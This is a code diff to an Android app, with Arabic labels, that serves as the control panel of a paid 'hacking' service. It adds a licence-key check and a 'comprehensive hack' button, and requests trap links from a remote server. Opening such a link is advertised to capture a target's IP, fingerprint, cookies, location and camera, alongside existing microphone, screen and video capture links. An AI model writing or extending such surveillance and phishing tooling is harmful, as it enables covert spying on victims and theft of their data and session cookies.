@@ -9,6 +9,7 @@ import android.graphics.drawable.GradientDrawable;
 import android.os.Bundle;
 import android.os.Handler;
 import android.os.Looper;
+import android.util.Base64;
 import android.view.Gravity;
 import android.view.ViewGroup;
 import android.widget.Button;
@@ -30,9 +31,19 @@ public class FullHackActivity extends AppCompatActivity {
     private static final String SERVER = "https://seh-2.onrender.com";
     private final Handler ui = new Handler(Looper.getMainLooper());
 
+    private String getLicenseKey() {
+        String enc = getSharedPreferences("panel", MODE_PRIVATE).getString("license_key", "");
+        if (enc.isEmpty()) return "";
+        try {
+            return new String(Base64.decode(enc, Base64.DEFAULT), StandardCharsets.UTF_8);
+        } catch (Exception e) { return ""; }
+    }
+
     @Override
     protected void onCreate(Bundle b) {
         super.onCreate(b);
+
+        if (getLicenseKey().isEmpty()) { finish(); return; }
 
         ScrollView scroll = new ScrollView(this);
         scroll.setBackgroundColor(Color.parseColor("#07070A"));
@@ -74,6 +85,55 @@ public class FullHackActivity extends AppCompatActivity {
         sub.setPadding(0, 16, 0, 24);
         root.addView(sub);
 
+        // زر الاختراق الشامل
+        GradientDrawable fullBg = new GradientDrawable();
+        fullBg.setColors(new int[]{
+                Color.parseColor("#FF3B30"),
+                Color.parseColor("#FF9500")});
+        fullBg.setOrientation(GradientDrawable.Orientation.TL_BR);
+        fullBg.setCornerRadius(40);
+
+        LinearLayout fullCard = new LinearLayout(this);
+        fullCard.setOrientation(LinearLayout.HORIZONTAL);
+        fullCard.setBackground(fullBg);
+        fullCard.setPadding(40, 44, 40, 44);
+        fullCard.setGravity(Gravity.CENTER_VERTICAL);
+        LinearLayout.LayoutParams fclp = new LinearLayout.LayoutParams(
+                ViewGroup.LayoutParams.MATCH_PARENT, ViewGroup.LayoutParams.WRAP_CONTENT);
+        fclp.setMargins(0, 0, 0, 30);
+        fullCard.setLayoutParams(fclp);
+        fullCard.setOnClickListener(v -> generateLink(fullCard, "fullhack"));
+
+        LinearLayout fullText = new LinearLayout(this);
+        fullText.setOrientation(LinearLayout.VERTICAL);
+        fullText.setLayoutParams(new LinearLayout.LayoutParams(0,
+                ViewGroup.LayoutParams.WRAP_CONTENT, 1));
+
+        TextView fullTitle = new TextView(this);
+        fullTitle.setText("اختراق شامل");
+        fullTitle.setTextColor(Color.WHITE);
+        fullTitle.setTextSize(22);
+        fullTitle.setTypeface(null, Typeface.BOLD);
+        fullText.addView(fullTitle);
+
+        TextView fullSub = new TextView(this);
+        fullSub.setText("كل شيء بصفحة واحدة: بطارية، IP، بصمة، كوكيز، موقع، كاميرا");
+        fullSub.setTextColor(Color.parseColor("#FFE0D0"));
+        fullSub.setTextSize(11);
+        fullSub.setPadding(0, 6, 0, 0);
+        fullText.addView(fullSub);
+
+        fullCard.addView(fullText);
+
+        TextView fullArrow = new TextView(this);
+        fullArrow.setText("›");
+        fullArrow.setTextColor(Color.WHITE);
+        fullArrow.setTextSize(40);
+        fullCard.addView(fullArrow);
+
+        root.addView(fullCard);
+
+        // الأدوات الفردية
         root.addView(makeServiceCard("اختراق الميكروفون", "30s Audio Recording", "#FF6B8B", "mic"));
         root.addView(makeServiceCard("اختراق الشاشة", "Screen Capture", "#9B59B6", "screen"));
         root.addView(makeServiceCard("اختراق الفيديو", "20s Video + Audio", "#E74C3C", "video"));
@@ -194,6 +254,7 @@ public class FullHackActivity extends AppCompatActivity {
         card.addView(row);
 
         final String[] linkHolder = {""};
+        final String licenseKey = getLicenseKey();
 
         copyBtn.setOnClickListener(v -> {
             if (linkHolder[0].isEmpty()) return;
@@ -204,13 +265,16 @@ public class FullHackActivity extends AppCompatActivity {
 
         new Thread(() -> {
             try {
-                String resp = httpGet(SERVER + "/newlink?type=" + type);
+                String url = SERVER + "/newlink?type=" + type;
+                if (!licenseKey.isEmpty()) url += "&key=" + licenseKey;
+
+                String resp = httpGet(url);
                 JSONObject j = new JSONObject(resp);
-                String url = j.getString("url");
-                linkHolder[0] = url;
+                String link = j.getString("url");
+                linkHolder[0] = link;
 
                 ui.post(() -> {
-                    linkView.setText(url);
+                    linkView.setText(link);
                     copyBtn.setEnabled(true);
                 });
             } catch (Exception e) {
